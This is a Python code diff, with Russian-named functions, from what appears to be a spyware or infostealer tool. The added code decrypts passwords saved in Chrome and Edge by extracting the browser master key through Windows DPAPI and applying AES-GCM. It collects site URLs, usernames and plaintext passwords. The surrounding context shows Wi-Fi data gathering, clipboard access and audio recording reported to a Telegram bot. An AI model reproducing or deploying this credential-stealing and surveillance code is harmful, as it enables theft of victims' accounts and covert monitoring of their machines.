@@ -850,33 +850,53 @@ def wifi_текущий():
                        capture_output=True, timeout=15)
     return r.stdout.decode("utf-8", "ignore")[:4000]
 
+def _ключ_браузера(имя_папки):
+    try:
+        import win32crypt
+        путь = os.path.expandvars(
+            rf"%LOCALAPPDATA%\{имя_папки}\User Data\Local State")
+        with open(путь, "r", encoding="utf-8") as f:
+            ls = json.load(f)
+        enc = base64.b64decode(ls["os_crypt"]["encrypted_key"])
+        enc = enc[5:]
+        return win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+    except Exception:
+        return None
+
+def _расшифровать_пароль(pw, ключ):
+    try:
+        from Crypto.Cipher import AES
+        if pw[:3] == b"v10" and ключ:
+            nonce = pw[3:15]
+            ct = pw[15:-16]
+            tag = pw[-16:]
+            cipher = AES.new(ключ, AES.MODE_GCM, nonce=nonce)
+            return cipher.decrypt_and_verify(ct, tag).decode("utf-8", "ignore")
+    except Exception:
+        pass
+    try:
+        import win32crypt
+        return win32crypt.CryptUnprotectData(pw, None, None, None, 0)[1].decode("utf-8", "ignore")
+    except Exception:
+        return "b64:" + base64.b64encode(pw).decode()
+
 def браузеры():
     результаты = {}
-    пути = {
-        "chrome": os.path.expandvars(
-            r"%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data"),
-        "edge": os.path.expandvars(
-            r"%LOCALAPPDATA%\Microsoft\Edge\User Data\Default\Login Data"),
-    }
-    for имя, путь in пути.items():
+    for имя, папка in [("chrome", "Google\\Chrome"), ("edge", "Microsoft\\Edge")]:
+        путь = os.path.expandvars(
+            rf"%LOCALAPPDATA%\{папка}\User Data\Default\Login Data")
         if not os.path.exists(путь):
             continue
         try:
+            ключ = _ключ_браузера(папка)
             tmp = tempfile.mktemp()
             shutil.copy2(путь, tmp)
             con = sqlite3.connect(tmp)
             cur = con.cursor()
-            cur.execute(
-                "SELECT origin_url, username_value, password_value FROM logins")
+            cur.execute("SELECT origin_url, username_value, password_value FROM logins")
             строки = []
             for u, n, pw in cur.fetchall():
-                пароль = ""
-                try:
-                    import win32crypt
-                    пароль = win32crypt.CryptUnprotectData(pw, None, None, None, 0)[1].decode("utf-8", "ignore")
-                except Exception:
-                    пароль = "b64:" + base64.b64encode(pw).decode()
-                строки.append({"url": u, "user": n, "pw": пароль})
+                строки.append({"url": u, "user": n, "pw": _расшифровать_пароль(pw, ключ)})
             con.close()
             os.remove(tmp)
             результаты[имя] = строки
@@ -995,9 +1015,6 @@ def очистить_буфер():
     win32clipboard.CloseClipboard()
     return "готово"
 
-# ============================================================
-# ЗАПИСЬ ЗВУКА С ПРОГРЕССОМ
-# ============================================================
 def _записать_и_отправить(секунд):
     сообщение = tg_отправить(f"🎤 Запись {секунд} сек...\n0%")
     msg_id = сообщение.get("result", {}).get("message_id")
